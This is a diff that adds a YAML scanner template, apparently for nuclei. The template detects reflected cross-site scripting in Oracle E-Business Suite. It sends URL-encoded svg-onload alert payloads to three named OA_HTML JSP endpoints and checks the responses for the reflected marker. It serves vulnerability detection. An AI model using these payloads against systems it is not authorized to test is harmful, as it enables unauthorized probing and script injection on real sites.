@@ -1,0 +1,48 @@
+id: oracle-ebs-xss
+name: Oracle E-Business Suite - Cross-Site Scripting
+author: dhiyaneshDk
+severity: medium
+description: Oracle E-Business Suite is vulnerable to Cross Site Scripting.
+tags:
+- oracle
+- xss
+- ebs
+- vuln
+- nuclei
+references:
+- https://www.blackhat.com/docs/us-16/materials/us-16-Litchfield-Hackproofing-Oracle-eBusiness-Suite.pdf
+- http://www.davidlitchfield.com/AssessingOraclee-BusinessSuite11i.pdf
+info:
+  cwe-id: CWE-79
+  imported-from: nuclei
+  limitations: Every step is sent even when an earlier one did not match; it is reported only when all of them did.
+variables:
+  randstr: pa9KDItqCMr7TW7n
+requests:
+- method: GET
+  path:
+  - /
+  redirects: true
+- method: GET
+  path:
+  - /OA_HTML/jtfLOVInProcess.jsp%3FAAA%3DAAAAAAAAAA%27%22%3E%3Csvg%2Fonload%3Dalert('pa9KDItqCMr7TW7n')%3E
+  - /OA_HTML/oksAutoRenewalHelp.jsp%3Fthanks%3D%27%22%3E%3Csvg%2Fonload%3Dalert('pa9KDItqCMr7TW7n')%3E
+  - /OA_HTML/ieuiMeetingErrorDisplay.jsp%3FErrCode%3D%27%22%3E%3Csvg%2Fonload%3Dalert('pa9KDItqCMr7TW7n')%3E
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: word
+    words:
+    - <svg/onload=alert('pa9KDItqCMr7TW7n')>
+  - type: status
+    status:
+    - 200
+  - type: word
+    part: header
+    words:
+    - text/html
+    case-insensitive: true
+  - type: dsl
+    condition: and
+    dsl:
+    - (contains(to_lower(header_1), "oa_html") || contains(to_lower(body_1), "oa_html"))
